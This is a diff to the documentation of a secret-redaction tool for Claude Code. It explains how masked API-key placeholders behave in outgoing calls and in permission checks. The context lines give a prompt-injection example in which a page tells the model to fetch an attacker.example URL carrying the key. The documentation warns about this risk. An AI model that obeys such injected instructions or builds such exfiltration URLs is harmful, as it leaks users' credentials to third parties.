@@ -47,7 +47,7 @@ Every tool, remote ones included: WebFetch, WebSearch, MCP tools. Two fields kee
 
 - **A placeholder in an outgoing call sends the real value.** One the model echoes into `gh pr create --body`, a commit message or a WebFetch URL goes out as the value itself. To send the placeholder text instead, escape it (`⟦!API_KEY_n⟧`, see [What it refuses](#what-it-refuses)).
 - **A prompt injection can send a value out.** A page or file that tells the model to fetch `https://attacker.example/?k=⟦API_KEY_n⟧` gets the real key sent there. The placeholder keeps a value from the model, not from the services the model calls.
-- **The permission check sees the real values**, as it runs after the restore. On your machine that is no request, but in auto mode it asks a model, its classifier. So a call that carries a masked value skips the classifier and asks you, even in auto mode; with nobody to ask (a headless run) it is refused.
+- **The permission check sees the real values**, as it runs after the restore. On your machine that is no request, but in auto mode it asks a model, its classifier. So a call that carries a masked value skips the classifier and asks you, even in auto mode; with nobody to ask (a headless run) it is refused. There is no setting to send such a call to the classifier masked: Claude Code pins the input a permission hook judges, so redact can't hand it a masked copy.
 
 ## Use
 
